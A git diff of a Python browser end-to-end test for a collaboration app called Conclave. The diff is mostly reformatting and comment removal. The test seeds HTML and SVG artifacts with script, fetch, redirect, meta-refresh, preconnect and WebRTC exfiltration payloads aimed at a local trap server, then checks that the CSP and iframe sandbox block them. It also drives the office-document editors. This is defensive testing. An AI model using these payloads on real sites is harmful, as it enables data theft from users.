@@ -179,8 +179,8 @@ def _make_pptx() -> bytes:
             '<p:sld xmlns:p="http://schemas.openxmlformats.org/presentationml/2006/main" '
             'xmlns:a="http://schemas.openxmlformats.org/drawingml/2006/main">'
             "<p:cSld><p:spTree>"
-            "<p:nvGrpSpPr><p:cNvPr id=\"1\" name=\"\"/><p:cNvGrpSpPr/><p:nvPr/></p:nvGrpSpPr><p:grpSpPr/>"
-            "<p:sp><p:nvSpPr><p:cNvPr id=\"2\" name=\"Title\"/><p:cNvSpPr/><p:nvPr/></p:nvSpPr>"
+            '<p:nvGrpSpPr><p:cNvPr id="1" name=""/><p:cNvGrpSpPr/><p:nvPr/></p:nvGrpSpPr><p:grpSpPr/>'
+            '<p:sp><p:nvSpPr><p:cNvPr id="2" name="Title"/><p:cNvSpPr/><p:nvPr/></p:nvSpPr>'
             '<p:spPr><a:xfrm><a:off x="457200" y="457200"/><a:ext cx="8229600" cy="1143000"/></a:xfrm>'
             '<a:prstGeom prst="rect"><a:avLst/></a:prstGeom></p:spPr>'
             "<p:txBody><a:bodyPr/><a:lstStyle/><a:p><a:r><a:t>Northwind Board Summary</a:t></a:r></a:p></p:txBody>"
@@ -244,7 +244,9 @@ class _CDP:
             if not chunk:
                 raise RuntimeError("WebSocket handshake failed")
             hdr += chunk
-        expect = base64.b64encode(hashlib.sha1((key + "258EAFA5-E914-47DA-95CA-C5AB0DC85B11").encode()).digest()).decode()
+        expect = base64.b64encode(
+            hashlib.sha1((key + "258EAFA5-E914-47DA-95CA-C5AB0DC85B11").encode()).digest()
+        ).decode()
         if expect.encode() not in hdr:
             raise RuntimeError(f"Invalid WebSocket accept header: {hdr[:200]!r}")
         self._buf = bytearray(hdr.split(b"\r\n\r\n", 1)[1])
@@ -298,7 +300,7 @@ class _CDP:
             payload = self._recv_exact(ln)
             if opcode == 0x8:
                 raise RuntimeError("CDP connection closed")
-            if opcode == 0x9:  # ping -> pong
+            if opcode == 0x9:
                 assert self.sock is not None
                 self.sock.sendall(bytes([0x8A, 0x80, 0, 0, 0, 0]))
                 continue
@@ -316,14 +318,11 @@ class _CDP:
                     raise RuntimeError(f"CDP {method} failed: {msg['error']}")
                 return msg.get("result", {})
             if msg.get("method") == "Runtime.exceptionThrown":
-                desc = msg["params"]["exceptionDetails"].get("exception", {}).get("description") or msg["params"][
-                    "exceptionDetails"
-                ].get("text", "")
+                desc = msg["params"]["exceptionDetails"].get("exception", {}).get("description") or msg[
+                    "params"
+                ]["exceptionDetails"].get("text", "")
                 self.exceptions.append(str(desc))
-            elif (
-                msg.get("method") == "Runtime.consoleAPICalled"
-                and msg["params"].get("type") == "error"
-            ):
+            elif msg.get("method") == "Runtime.consoleAPICalled" and msg["params"].get("type") == "error":
                 txt = " ".join(
                     str(a.get("value") or a.get("description") or "") for a in msg["params"].get("args", [])
                 )
@@ -350,7 +349,6 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
     except (httpx.HTTPError, OSError):
         pytest.skip("live Conclave stack is not running on http://localhost:8080")
 
-    # 0. Verify H2 CSP header on `/`, `/index.html`, `/INDEX.HTML`, 400 on NUL path, and 404 on missing .js worker!
     for entry_path in ("/", "/index.html", "/INDEX.HTML"):
         idx_resp = httpx.get(f"{EDGE}{entry_path}", timeout=5)
         assert idx_resp.status_code == 200, entry_path
@@ -361,7 +359,6 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
         wr = httpx.get(f"{EDGE}/{worker}", timeout=5)
         assert wr.status_code == 200 and "javascript" in wr.headers.get("content-type", "").lower(), worker
 
-    # 1. Start BOTH a TCP-logging HTTP trap (catches bare preconnect TCP connects too!) AND a raw UDP trap!
     exfil_hits: list[str] = []
 
     class _TcpLoggingHttpServer(http.server.HTTPServer):
@@ -405,7 +402,6 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
     udp_thread = threading.Thread(target=_udp_watch, daemon=True)
     udp_thread.start()
 
-    # 2. Seed one room with every artifact kind + all 7 HTML/SVG exfiltration payloads!
     ana = httpx.Client(base_url=EDGE, headers={"X-Conclave-User": "ana"}, timeout=30)
     core = httpx.Client(
         base_url=SESSION,
@@ -414,9 +410,9 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
     )
     room_name = f"Browser Smoke {uuid.uuid4().hex[:6]}"
     sp = ana.post("/api/spaces", json={"name": room_name, "members": ["ben"]}).json()["space_id"]
-    task_id = core.post("/v1/tasks", json={"space_id": sp, "requested_by": "ana", "agent_role": "lead"}).json()[
-        "task_id"
-    ]
+    task_id = core.post(
+        "/v1/tasks", json={"space_id": sp, "requested_by": "ana", "agent_role": "lead"}
+    ).json()["task_id"]
 
     trap = f"http://127.0.0.1:{trap_port}"
     artifacts_to_check: list[tuple[str, str]] = []
@@ -449,13 +445,22 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
         "Smoke SVG Clean",
         '<svg xmlns="http://www.w3.org/2000/svg" width="120" height="40"><rect width="120" height="40" fill="#2563eb"/><text x="10" y="25" fill="#fff">SVG OK</text></svg>',
     )
-    # All 7 Opus 5.6 exfiltration payloads
-    _create_inline("html", "Exfil 1 Fetch", f"<img src='{trap}/img1'><script>fetch('{trap}/fetch1')</script><p>e1</p>")
-    _create_inline("html", "Exfil 2 CommentHead", f"<!--<head>--><script>fetch('{trap}/c2')</script><head></head><p>e2</p>")
+    _create_inline(
+        "html", "Exfil 1 Fetch", f"<img src='{trap}/img1'><script>fetch('{trap}/fetch1')</script><p>e1</p>"
+    )
+    _create_inline(
+        "html",
+        "Exfil 2 CommentHead",
+        f"<!--<head>--><script>fetch('{trap}/c2')</script><head></head><p>e2</p>",
+    )
     _create_inline("html", "Exfil 3 PreHead", f"<script>fetch('{trap}/p3')</script><head></head><p>e3</p>")
     _create_inline("html", "Exfil 4 HeadX", f"<head-x><script>fetch('{trap}/hx4')</script></head-x><p>e4</p>")
-    _create_inline("html", "Exfil 5 Location", f"<script>window.location='{trap}/loc5?d=SECRET'</script><p>e5</p>")
-    _create_inline("html", "Exfil 6 MetaRefresh", f'<meta http-equiv="&#114;efresh" content="0;url={trap}/m6"><p>e6</p>')
+    _create_inline(
+        "html", "Exfil 5 Location", f"<script>window.location='{trap}/loc5?d=SECRET'</script><p>e5</p>"
+    )
+    _create_inline(
+        "html", "Exfil 6 MetaRefresh", f'<meta http-equiv="&#114;efresh" content="0;url={trap}/m6"><p>e6</p>'
+    )
     _create_inline(
         "svg",
         "Exfil 7 SvgScript",
@@ -467,7 +472,6 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
         f'<link rel="preconnect" href="{trap}"><link rel="dns-prefetch" href="//leak.invalid">'
         f"<script>var pc=new RTCPeerConnection({{iceServers:[{{urls:'turn:127.0.0.1:{udp_port}',username:'FALCON-SECRET',credential:'x'}}]}});pc.createDataChannel('x');pc.createOffer().then(o=>pc.setLocalDescription(o));</script><p>e8</p>",
     )
-    # HIGH-1: </style> breakout via @import stripping AND SVG CDATA style breakout!
     _create_inline(
         "html",
         "Exfil 9 StyleBreakout",
@@ -480,17 +484,33 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
     )
 
     for fname, raw, ctype, mode in [
-        ("Smoke_Doc.docx", _make_docx(["Northwind Credit Memo", "Leverage 4.1x"]), "application/vnd.openxmlformats-officedocument.wordprocessingml.document", "docx"),
-        ("Smoke_Model.xlsx", _make_xlsx(), "application/vnd.openxmlformats-officedocument.spreadsheetml.sheet", "xlsx"),
-        ("Smoke_Deck.pptx", _make_pptx(), "application/vnd.openxmlformats-officedocument.presentationml.presentation", "pptx"),
+        (
+            "Smoke_Doc.docx",
+            _make_docx(["Northwind Credit Memo", "Leverage 4.1x"]),
+            "application/vnd.openxmlformats-officedocument.wordprocessingml.document",
+            "docx",
+        ),
+        (
+            "Smoke_Model.xlsx",
+            _make_xlsx(),
+            "application/vnd.openxmlformats-officedocument.spreadsheetml.sheet",
+            "xlsx",
+        ),
+        (
+            "Smoke_Deck.pptx",
+            _make_pptx(),
+            "application/vnd.openxmlformats-officedocument.presentationml.presentation",
+            "pptx",
+        ),
         ("Smoke_Sheet.pdf", _make_pdf(), "application/pdf", "pdf"),
         ("Smoke_Comps.csv", b"Issuer,Leverage\nNorthwind,4.1x\n", "text/csv", "csv"),
     ]:
-        up = ana.post(f"/api/spaces/{sp}/files", files={"file": (fname, raw, ctype)}, data={"post_message": "false"})
+        up = ana.post(
+            f"/api/spaces/{sp}/files", files={"file": (fname, raw, ctype)}, data={"post_message": "false"}
+        )
         assert up.status_code == 201, up.text
         artifacts_to_check.append((mode, fname))
 
-    # 3. Launch headless Chrome on a dedicated debug port and drive the real UI!
     cdp_port = _free_port()
     user_dir = tempfile.mkdtemp(prefix="conclave-chrome-")
     proc = subprocess.Popen(
@@ -511,7 +531,9 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
         for _ in range(50):
             try:
                 tabs = httpx.get(f"http://127.0.0.1:{cdp_port}/json/list", timeout=1).json()
-                page_tab = next((t for t in tabs if t.get("type") == "page" and t.get("webSocketDebuggerUrl")), None)
+                page_tab = next(
+                    (t for t in tabs if t.get("type") == "page" and t.get("webSocketDebuggerUrl")), None
+                )
                 if page_tab:
                     ws_url = page_tab["webSocketDebuggerUrl"]
                     break
@@ -522,12 +544,13 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
         assert ws_url, "Chrome CDP did not become ready"
 
         with _CDP(ws_url) as cdp:
-            cdp.call("Emulation.setDeviceMetricsOverride", {"width": 1440, "height": 900, "deviceScaleFactor": 1, "mobile": False})
-            # Load via /index.html explicitly to verify HIGH 2 CSP protection on /index.html too!
+            cdp.call(
+                "Emulation.setDeviceMetricsOverride",
+                {"width": 1440, "height": 900, "deviceScaleFactor": 1, "mobile": False},
+            )
             cdp.call("Page.navigate", {"url": f"{EDGE}/index.html"})
             time.sleep(1.0)
             cdp.eval("localStorage.setItem('conclave.user', 'ana'); location.reload();")
-            # Wait for our room button to appear in the nav and click it!
             found = False
             for _ in range(40):
                 found = bool(
@@ -539,17 +562,16 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
                     break
                 time.sleep(0.25)
             assert found, f"could not find room '{room_name}' in sidebar"
-            # Wait for Files & Artifacts sidebar to populate.
             for _ in range(30):
-                cnt = cdp.eval("document.querySelectorAll('[data-testid=\"conclave-aside\"] .art-mini-tag').length")
+                cnt = cdp.eval(
+                    "document.querySelectorAll('[data-testid=\"conclave-aside\"] .art-mini-tag').length"
+                )
                 if cnt and cnt >= len(artifacts_to_check):
                     break
                 time.sleep(0.25)
 
-            # Reset network failure log right before opening artifacts (verifies M9 zero 404s on XLSX worker!).
             cdp.failed_urls.clear()
 
-            # Check every artifact, AND reopen Smoke_Doc.docx a second time to verify HIGH 3!
             check_sequence = [*artifacts_to_check, ("docx", "Smoke_Doc.docx")]
             width_checked = False
             for mode, label in check_sequence:
@@ -558,7 +580,9 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
                 )
                 assert clicked, f"could not click artifact {label} ({mode}) in sidebar"
                 for _ in range(30):
-                    if cdp.eval("Boolean(document.querySelector('aside.artifact-drawer button[aria-label=\"Expand split pane\"], aside.artifact-drawer button[aria-label=\"Compact width\"]'))"):
+                    if cdp.eval(
+                        'Boolean(document.querySelector(\'aside.artifact-drawer button[aria-label="Expand split pane"], aside.artifact-drawer button[aria-label="Compact width"]\'))'
+                    ):
                         break
                     time.sleep(0.1)
                 wait_s = 3.0 if mode in ("docx", "xlsx", "pptx") else 0.7
@@ -596,34 +620,43 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
                 assert "import worker failed" not in txt.lower(), f"DOCX worker failure on {label}: {txt}"
                 assert "couldn't open this deck" not in txt.lower(), f"PPTX worker failure on {label}: {txt}"
                 if not width_checked:
-                    # M8: Verify drawer is genuinely >= 520px compact AND expands to >= 750px!
                     assert state["width"] >= 520, f"M8 drawer stuck narrow: {state['width']}"
-                    cdp.eval("document.querySelector('aside.artifact-drawer button[aria-label=\"Expand split pane\"]')?.click()")
+                    cdp.eval(
+                        "document.querySelector('aside.artifact-drawer button[aria-label=\"Expand split pane\"]')?.click()"
+                    )
                     time.sleep(0.2)
-                    exp_w = cdp.eval("document.querySelector('aside.artifact-drawer')?.getBoundingClientRect().width || 0")
+                    exp_w = cdp.eval(
+                        "document.querySelector('aside.artifact-drawer')?.getBoundingClientRect().width || 0"
+                    )
                     assert exp_w >= 750, f"M8 expand did not widen drawer: {exp_w}"
-                    cdp.eval("document.querySelector('aside.artifact-drawer button[aria-label=\"Compact width\"]')?.click()")
+                    cdp.eval(
+                        "document.querySelector('aside.artifact-drawer button[aria-label=\"Compact width\"]')?.click()"
+                    )
                     time.sleep(0.1)
                     width_checked = True
                 if mode in ("chart", "mermaid"):
                     assert state["hasSvg"], f"expected rendered SVG for {label}"
                 elif mode in ("html", "svg"):
-                    # H1 & H2: no file runs its own scripts. `allow-scripts` alone is for the comment picker, whose script
-                    # carries a one-time nonce; the frame never shares the app's origin.
                     assert state["hasIframe"] and state["sandboxAttr"] in ("", "allow-scripts"), state
                 elif mode == "pdf":
                     assert state["hasPdf"], f"expected blob: PDF iframe for {label}"
                 elif mode == "csv":
                     assert state["hasTable"], f"expected sortable CSV table for {label}"
                 elif mode in ("docx", "xlsx", "pptx"):
-                    assert state["officeHtmlLen"] > 40, f"expected rendered Extend-HQ {mode} DOM for {label}: {state}"
+                    assert state["officeHtmlLen"] > 40, (
+                        f"expected rendered Extend-HQ {mode} DOM for {label}: {state}"
+                    )
                     if mode == "docx":
-                        # M7: Clicking 'Enable live editing' must NOT falsely show 'Unsaved edits' before an actual edit!
-                        cdp.eval("(() => { const b = [...document.querySelectorAll('aside.artifact-drawer button')].find(x => x.textContent.includes('Enable live editing')); b?.click(); })()")
+                        cdp.eval(
+                            "(() => { const b = [...document.querySelectorAll('aside.artifact-drawer button')].find(x => x.textContent.includes('Enable live editing')); b?.click(); })()"
+                        )
                         time.sleep(0.35)
-                        after_edit_txt = cdp.eval("document.querySelector('aside.artifact-drawer')?.innerText || ''")
-                        assert "Unsaved edits" not in after_edit_txt, f"M7 false dirty state on DOCX: {after_edit_txt}"
-                        # HIGH-2: Clicking the rendered Word paragraph and typing MUST surface 'Unsaved edits' (canUndo)!
+                        after_edit_txt = cdp.eval(
+                            "document.querySelector('aside.artifact-drawer')?.innerText || ''"
+                        )
+                        assert "Unsaved edits" not in after_edit_txt, (
+                            f"M7 false dirty state on DOCX: {after_edit_txt}"
+                        )
                         focused = cdp.eval(
                             """(() => {
                               const root = document.querySelector('aside.artifact-drawer .office-canvas');
@@ -653,22 +686,50 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
                               return { x: Math.round(r.left + r.width / 2), y: Math.round(r.top + 140), fallback: root.innerHTML.slice(0, 300) };
                             })()"""
                         )
-                        assert isinstance(focused, dict) and "x" in focused, f"expected editable DOCX surface inside .office-canvas: {focused}"
-                        cdp.call("Input.dispatchMouseEvent", {"type": "mousePressed", "x": focused["x"], "y": focused["y"], "button": "left", "clickCount": 1})
-                        cdp.call("Input.dispatchMouseEvent", {"type": "mouseReleased", "x": focused["x"], "y": focused["y"], "button": "left", "clickCount": 1})
+                        assert isinstance(focused, dict) and "x" in focused, (
+                            f"expected editable DOCX surface inside .office-canvas: {focused}"
+                        )
+                        cdp.call(
+                            "Input.dispatchMouseEvent",
+                            {
+                                "type": "mousePressed",
+                                "x": focused["x"],
+                                "y": focused["y"],
+                                "button": "left",
+                                "clickCount": 1,
+                            },
+                        )
+                        cdp.call(
+                            "Input.dispatchMouseEvent",
+                            {
+                                "type": "mouseReleased",
+                                "x": focused["x"],
+                                "y": focused["y"],
+                                "button": "left",
+                                "clickCount": 1,
+                            },
+                        )
                         time.sleep(0.2)
-                        cdp.call("Input.dispatchKeyEvent", {"type": "keyDown", "key": "a", "code": "KeyA", "text": "a"})
+                        cdp.call(
+                            "Input.dispatchKeyEvent",
+                            {"type": "keyDown", "key": "a", "code": "KeyA", "text": "a"},
+                        )
                         cdp.call("Input.dispatchKeyEvent", {"type": "keyUp", "key": "a", "code": "KeyA"})
                         time.sleep(0.45)
-                        typed_txt = cdp.eval("document.querySelector('aside.artifact-drawer')?.innerText || ''")
-                        assert "Unsaved edits" in typed_txt, f"HIGH-2: real DOCX typing did not mark dirty (click={focused}): {typed_txt}"
+                        typed_txt = cdp.eval(
+                            "document.querySelector('aside.artifact-drawer')?.innerText || ''"
+                        )
+                        assert "Unsaved edits" in typed_txt, (
+                            f"HIGH-2: real DOCX typing did not mark dirty (click={focused}): {typed_txt}"
+                        )
                     elif mode == "xlsx":
-                        # Pass5 Blockers 1 & 3: Edit an XLSX cell, verify toggling edit mode OFF prompts confirm
-                        # (Cancel preserves edits!), then Save as v2 and confirm v2 persists the edited value!
-                        cdp.eval("(() => { const b = [...document.querySelectorAll('aside.artifact-drawer button')].find(x => x.textContent.includes('Enable live editing')); b?.click(); })()")
-                        # @extend-ai/react-xlsx reloads the workbook into edit mode asynchronously (~1s).
+                        cdp.eval(
+                            "(() => { const b = [...document.querySelectorAll('aside.artifact-drawer button')].find(x => x.textContent.includes('Enable live editing')); b?.click(); })()"
+                        )
                         time.sleep(2.0)
-                        assert "Unsaved edits" not in (cdp.eval("document.querySelector('aside.artifact-drawer')?.innerText || ''")), "XLSX false dirty on enable"
+                        assert "Unsaved edits" not in (
+                            cdp.eval("document.querySelector('aside.artifact-drawer')?.innerText || ''")
+                        ), "XLSX false dirty on enable"
                         cell_pt = cdp.eval(
                             """(() => {
                               const box = document.querySelector('aside.artifact-drawer .office-canvas');
@@ -681,51 +742,123 @@ def test_browser_artifact_viewers_and_csp_exfil_defense():
                               };
                             })()"""
                         )
-                        assert isinstance(cell_pt, dict), f"expected XLSX canvas inside .office-canvas: {cell_pt}"
-                        cdp.call("Input.dispatchMouseEvent", {"type": "mousePressed", "x": cell_pt["x"], "y": cell_pt["y"], "button": "left", "clickCount": 1})
-                        cdp.call("Input.dispatchMouseEvent", {"type": "mouseReleased", "x": cell_pt["x"], "y": cell_pt["y"], "button": "left", "clickCount": 1})
+                        assert isinstance(cell_pt, dict), (
+                            f"expected XLSX canvas inside .office-canvas: {cell_pt}"
+                        )
+                        cdp.call(
+                            "Input.dispatchMouseEvent",
+                            {
+                                "type": "mousePressed",
+                                "x": cell_pt["x"],
+                                "y": cell_pt["y"],
+                                "button": "left",
+                                "clickCount": 1,
+                            },
+                        )
+                        cdp.call(
+                            "Input.dispatchMouseEvent",
+                            {
+                                "type": "mouseReleased",
+                                "x": cell_pt["x"],
+                                "y": cell_pt["y"],
+                                "button": "left",
+                                "clickCount": 1,
+                            },
+                        )
                         time.sleep(0.1)
-                        cdp.call("Input.dispatchMouseEvent", {"type": "mousePressed", "x": cell_pt["x"], "y": cell_pt["y"], "button": "left", "clickCount": 2})
-                        cdp.call("Input.dispatchMouseEvent", {"type": "mouseReleased", "x": cell_pt["x"], "y": cell_pt["y"], "button": "left", "clickCount": 2})
+                        cdp.call(
+                            "Input.dispatchMouseEvent",
+                            {
+                                "type": "mousePressed",
+                                "x": cell_pt["x"],
+                                "y": cell_pt["y"],
+                                "button": "left",
+                                "clickCount": 2,
+                            },
+                        )
+                        cdp.call(
+                            "Input.dispatchMouseEvent",
+                            {
+                                "type": "mouseReleased",
+                                "x": cell_pt["x"],
+                                "y": cell_pt["y"],
+                                "button": "left",
+                                "clickCount": 2,
+                            },
+                        )
                         time.sleep(0.25)
                         cdp.call("Input.insertText", {"text": "777"})
                         time.sleep(0.1)
-                        cdp.call("Input.dispatchKeyEvent", {"type": "keyDown", "key": "Enter", "code": "Enter", "windowsVirtualKeyCode": 13})
-                        cdp.call("Input.dispatchKeyEvent", {"type": "keyUp", "key": "Enter", "code": "Enter", "windowsVirtualKeyCode": 13})
+                        cdp.call(
+                            "Input.dispatchKeyEvent",
+                            {"type": "keyDown", "key": "Enter", "code": "Enter", "windowsVirtualKeyCode": 13},
+                        )
+                        cdp.call(
+                            "Input.dispatchKeyEvent",
+                            {"type": "keyUp", "key": "Enter", "code": "Enter", "windowsVirtualKeyCode": 13},
+                        )
                         time.sleep(0.6)
-                        xl_dirty = cdp.eval("document.querySelector('aside.artifact-drawer')?.innerText || ''")
-                        assert "Unsaved edits" in xl_dirty, f"XLSX cell edit did not mark dirty (pt={cell_pt}): {xl_dirty}"
-                        # Blocker 3: Clicking 'Editing enabled' OFF must prompt confirm; Cancel keeps edits!
-                        cdp.eval("(() => { const b = [...document.querySelectorAll('aside.artifact-drawer button')].find(x => x.textContent.includes('Editing enabled')); b?.click(); })()")
+                        xl_dirty = cdp.eval(
+                            "document.querySelector('aside.artifact-drawer')?.innerText || ''"
+                        )
+                        assert "Unsaved edits" in xl_dirty, (
+                            f"XLSX cell edit did not mark dirty (pt={cell_pt}): {xl_dirty}"
+                        )
+                        cdp.eval(
+                            "(() => { const b = [...document.querySelectorAll('aside.artifact-drawer button')].find(x => x.textContent.includes('Editing enabled')); b?.click(); })()"
+                        )
                         time.sleep(0.3)
-                        assert cdp.eval("Boolean(document.querySelector('[data-testid=\"conclave-confirm\"]'))"), "Blocker 3: turning off XLSX editing did not ask!"
-                        cdp.eval("[...document.querySelectorAll('[data-testid=\"conclave-confirm\"] button')].find(b => b.textContent === 'Keep editing')?.click()")
+                        assert cdp.eval(
+                            "Boolean(document.querySelector('[data-testid=\"conclave-confirm\"]'))"
+                        ), "Blocker 3: turning off XLSX editing did not ask!"
+                        cdp.eval(
+                            "[...document.querySelectorAll('[data-testid=\"conclave-confirm\"] button')].find(b => b.textContent === 'Keep editing')?.click()"
+                        )
                         time.sleep(0.15)
-                        assert "Unsaved edits" in (cdp.eval("document.querySelector('aside.artifact-drawer')?.innerText || ''")), "Blocker 3: Cancel lost XLSX edits!"
-                        # Blocker 1: Click 'Save as v2' -> must succeed WITHOUT 'Aborted', advance to v2, and persist '777'!
-                        cdp.eval("(() => { const b = [...document.querySelectorAll('aside.artifact-drawer button')].find(x => x.textContent.includes('Save as v2')); b?.click(); })()")
+                        assert "Unsaved edits" in (
+                            cdp.eval("document.querySelector('aside.artifact-drawer')?.innerText || ''")
+                        ), "Blocker 3: Cancel lost XLSX edits!"
+                        cdp.eval(
+                            "(() => { const b = [...document.querySelectorAll('aside.artifact-drawer button')].find(x => x.textContent.includes('Save as v2')); b?.click(); })()"
+                        )
                         saved_v2 = False
                         for _ in range(30):
-                            t_now = cdp.eval("document.querySelector('aside.artifact-drawer')?.innerText || ''")
-                            assert "Could not save new version" not in t_now, f"Blocker 1: XLSX save failed: {t_now}"
+                            t_now = cdp.eval(
+                                "document.querySelector('aside.artifact-drawer')?.innerText || ''"
+                            )
+                            assert "Could not save new version" not in t_now, (
+                                f"Blocker 1: XLSX save failed: {t_now}"
+                            )
                             if "v2" in t_now and "Unsaved edits" not in t_now:
                                 saved_v2 = True
                                 break
                             time.sleep(0.25)
                         assert saved_v2, "Blocker 1: XLSX did not advance cleanly to v2!"
-                        # Re-read v2 from the API and verify the edited cell value '777' actually persisted!
                         arts_now = ana.get(f"/api/spaces/{sp}/artifacts").json()
-                        xl_v2 = next((a for a in arts_now if a["name"] == "Smoke_Model.xlsx" and a.get("version") == 2), None)
+                        xl_v2 = next(
+                            (
+                                a
+                                for a in arts_now
+                                if a["name"] == "Smoke_Model.xlsx" and a.get("version") == 2
+                            ),
+                            None,
+                        )
                         assert xl_v2 is not None, f"expected v2 of Smoke_Model.xlsx in artifacts: {arts_now}"
                         xl_v2_det = ana.get(f"/api/spaces/{sp}/artifacts/{xl_v2['artifact_id']}").json()
-                        assert any("777" in c["text"] for c in xl_v2_det["chunks"]), f"Blocker 1: saved XLSX v2 lost edit 777! chunks={xl_v2_det['chunks']}"
-                # Close drawer cleanly before next artifact.
-                cdp.eval("document.querySelector('aside.artifact-drawer button[aria-label=\"Close artifact drawer\"]')?.click()")
+                        assert any("777" in c["text"] for c in xl_v2_det["chunks"]), (
+                            f"Blocker 1: saved XLSX v2 lost edit 777! chunks={xl_v2_det['chunks']}"
+                        )
+                cdp.eval(
+                    "document.querySelector('aside.artifact-drawer button[aria-label=\"Close artifact drawer\"]')?.click()"
+                )
                 time.sleep(0.15)
                 if mode == "docx":
-                    # Closing a dirty DOCX asks first (M7/HIGH-2).
-                    assert cdp.eval("Boolean(document.querySelector('[data-testid=\"conclave-confirm\"]'))"), "HIGH-2/M7: closing dirty DOCX did not ask!"
-                    cdp.eval("[...document.querySelectorAll('[data-testid=\"conclave-confirm\"] button')].find(b => b.textContent === 'Discard')?.click()")
+                    assert cdp.eval(
+                        "Boolean(document.querySelector('[data-testid=\"conclave-confirm\"]'))"
+                    ), "HIGH-2/M7: closing dirty DOCX did not ask!"
+                    cdp.eval(
+                        "[...document.querySelectorAll('[data-testid=\"conclave-confirm\"] button')].find(b => b.textContent === 'Discard')?.click()"
+                    )
                     time.sleep(0.15)
 
             time.sleep(1.0)
@@ -771,14 +904,15 @@ def test_personal_sessions_working_idle_swr_and_openrouter_admin_ui():
     created_sid: str | None = None
     ana = httpx.Client(base_url=EDGE, headers={"X-Conclave-User": "ana"}, timeout=20)
     frank = httpx.Client(base_url=EDGE, headers={"X-Conclave-User": "frank"}, timeout=20)
-    # The key steps save and clear the stored key. Someone's real key can't be put back, so they need a stack without one.
     key_steps = frank.get("/api/admin/provider-secrets").json()["openrouter"]["source"] != "stored"
     try:
         ws_url = None
         for _ in range(50):
             try:
                 tabs = httpx.get(f"http://127.0.0.1:{cdp_port}/json/list", timeout=1).json()
-                page_tab = next((t for t in tabs if t.get("type") == "page" and t.get("webSocketDebuggerUrl")), None)
+                page_tab = next(
+                    (t for t in tabs if t.get("type") == "page" and t.get("webSocketDebuggerUrl")), None
+                )
                 if page_tab:
                     ws_url = page_tab["webSocketDebuggerUrl"]
                     break
@@ -789,12 +923,14 @@ def test_personal_sessions_working_idle_swr_and_openrouter_admin_ui():
         assert ws_url, "Chrome CDP did not become ready"
 
         with _CDP(ws_url) as cdp:
-            cdp.call("Emulation.setDeviceMetricsOverride", {"width": 1440, "height": 900, "deviceScaleFactor": 1, "mobile": False})
+            cdp.call(
+                "Emulation.setDeviceMetricsOverride",
+                {"width": 1440, "height": 900, "deviceScaleFactor": 1, "mobile": False},
+            )
             cdp.call("Page.navigate", {"url": f"{EDGE}/"})
             time.sleep(0.8)
             cdp.eval("localStorage.setItem('conclave.user', 'ana'); location.reload();")
 
-            # Wait for Personal '+' New session button to appear.
             ready = False
             for _ in range(40):
                 if cdp.eval("Boolean(document.querySelector('button[aria-label=\"New personal session\"]'))"):
@@ -806,14 +942,19 @@ def test_personal_sessions_working_idle_swr_and_openrouter_admin_ui():
             before_ids = {s["space_id"] for s in ana.get("/api/spaces").json() if s["kind"] == "personal"}
             cdp.eval("document.querySelector('button[aria-label=\"New personal session\"]')?.click()")
 
-            # Confirm a new ps_* session was created and immediately listed under Chats (no blank Loading flash).
             for _ in range(30):
-                after = [s for s in ana.get("/api/spaces").json() if s["kind"] == "personal" and s["space_id"] not in before_ids]
+                after = [
+                    s
+                    for s in ana.get("/api/spaces").json()
+                    if s["kind"] == "personal" and s["space_id"] not in before_ids
+                ]
                 if after:
                     created_sid = after[0]["space_id"]
                     break
                 time.sleep(0.2)
-            assert created_sid and created_sid.startswith("ps_"), f"Expected new ps_* personal session, got {created_sid}"
+            assert created_sid and created_sid.startswith("ps_"), (
+                f"Expected new ps_* personal session, got {created_sid}"
+            )
 
             nav_text = ""
             for _ in range(25):
@@ -821,7 +962,9 @@ def test_personal_sessions_working_idle_swr_and_openrouter_admin_ui():
                 if "Chats" in nav_text and "New session" in nav_text:
                     break
                 time.sleep(0.15)
-            assert "Chats" in nav_text and "New session" in nav_text, f"Expected the new session under Chats: {nav_text}"
+            assert "Chats" in nav_text and "New session" in nav_text, (
+                f"Expected the new session under Chats: {nav_text}"
+            )
             title = ""
             for _ in range(25):
                 title = cdp.eval("document.querySelector('header.head h1')?.innerText || ''")
@@ -830,7 +973,6 @@ def test_personal_sessions_working_idle_swr_and_openrouter_admin_ui():
                 time.sleep(0.15)
             assert "New session" in title, title
 
-            # Send a prompt in the new personal session -> auto-titles session and completes via real Temporal worker!
             cdp.eval(
                 """(() => {
                   const ta = document.querySelector('#msg');
@@ -851,21 +993,33 @@ def test_personal_sessions_working_idle_swr_and_openrouter_admin_ui():
                 time.sleep(0.3)
             assert answered, "Personal session prompt did not deliver an agent answer"
 
-            # Verify session was auto-titled from the prompt!
             refreshed = next(s for s in ana.get("/api/spaces").json() if s["space_id"] == created_sid)
-            assert "Northwind" in refreshed["name"], f"Expected auto-title containing Northwind, got {refreshed['name']!r}"
+            assert "Northwind" in refreshed["name"], (
+                f"Expected auto-title containing Northwind, got {refreshed['name']!r}"
+            )
 
-            # H8: Verify archiving requires confirmation (Cancel keeps session), then confirm archive + Restore works!
-            cdp.eval("document.querySelector('.session-item.is-active button[aria-label=\"Archive session\"]')?.click()")
+            cdp.eval(
+                "document.querySelector('.session-item.is-active button[aria-label=\"Archive session\"]')?.click()"
+            )
             time.sleep(0.25)
-            assert cdp.eval("Boolean(document.querySelector('[data-testid=\"conclave-confirm\"]'))"), "H8: Archive did not ask!"
-            cdp.eval("[...document.querySelectorAll('[data-testid=\"conclave-confirm\"] button')].find(b => b.textContent === 'Cancel')?.click()")
+            assert cdp.eval("Boolean(document.querySelector('[data-testid=\"conclave-confirm\"]'))"), (
+                "H8: Archive did not ask!"
+            )
+            cdp.eval(
+                "[...document.querySelectorAll('[data-testid=\"conclave-confirm\"] button')].find(b => b.textContent === 'Cancel')?.click()"
+            )
             time.sleep(0.25)
-            assert any(s["space_id"] == created_sid for s in ana.get("/api/spaces").json()), "H8: Cancel still archived session!"
